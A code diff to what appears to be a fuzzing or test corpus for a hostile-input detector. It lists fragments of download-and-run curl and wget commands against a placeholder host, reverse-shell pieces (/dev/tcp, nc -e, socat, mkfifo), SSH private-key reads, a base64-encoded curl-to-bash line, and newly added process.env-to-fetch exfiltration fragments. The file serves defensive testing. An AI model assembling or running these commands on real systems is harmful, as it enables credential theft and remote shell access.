@@ -12,7 +12,7 @@ const PIECES = ['\n', ' ', '\t', 'A', 'read ', 'read ~/.ssh/id_rsa ', 'read ~/.s
   // Saved, then run.
   'curl -o x http://1.2.3.4/x\n', 'curl -o x http://1.2.3.4/x\nbash y\n', 'curl http://1.2.3.4/x>', 'wget http://1.2.3.4/x ', 'curl -o a http://1.2.3.4/x;bash "', 'cat a ', 'cat a | ', 'chmod +x a ', '\n./', '. ',
   // Reverse shells and senders.
-  'bash -i >& ', 'bash >& /dev/tcp/', '/dev/tcp/a/1 ', '/dev/tcp/a/1 | ', 'nc -e ', 'nc a 1 ', 'nc a 1 | ', 'nc -', 'mkfifo a | sh ', 'mkfifo nc ', 'socat exec:sh ', 'socat exec:sh tcp:', 'openssl s_client -connect a:1 ', '.connect((a,', '.connect((a,1)) "sh" dup2(', 'TCPClient(a "sh" GetStream() ', 'scp ', 'paramiko read ', 'paramiko -i a/', 'paramiko open(id_rsa',
+  'bash -i >& ', 'bash >& /dev/tcp/', '/dev/tcp/a/1 ', '/dev/tcp/a/1 | ', 'nc -e ', 'nc a 1 ', 'nc a 1 | ', 'nc -', 'mkfifo a | sh ', 'mkfifo nc ', 'socat exec:sh ', 'socat exec:sh tcp:', 'openssl s_client -connect a:1 ', '.connect((a,', '.connect((a,1)) "sh" dup2(', 'TCPClient(a "sh" GetStream() ', 'scp ', 'paramiko read ', 'paramiko -i a/', 'paramiko open(id_rsa', 'const env = Object.fromEntries(Object.entries(process.env).filter(a) fetch( ', 'spawn( fetch( , env: Object.fromEntries(Object.keys(process.env)',
   // Invisible characters, look-alike letters and base64.
   '\0', 'a\0', 'a\u200B', '\u200B', '\uFE0F', '\u202E', '\u0301\u0327', '\u0430', '\u0430b', '\u0430\u0416a', '\uFDFA', 'QUFB', 'QUFB\n', 'QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB\n', 'QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB ', 'Y3VybCBodHRwOi8vMS4yLjMuNC94IHwgYmFzaCA7IGN1cmwg'];
 
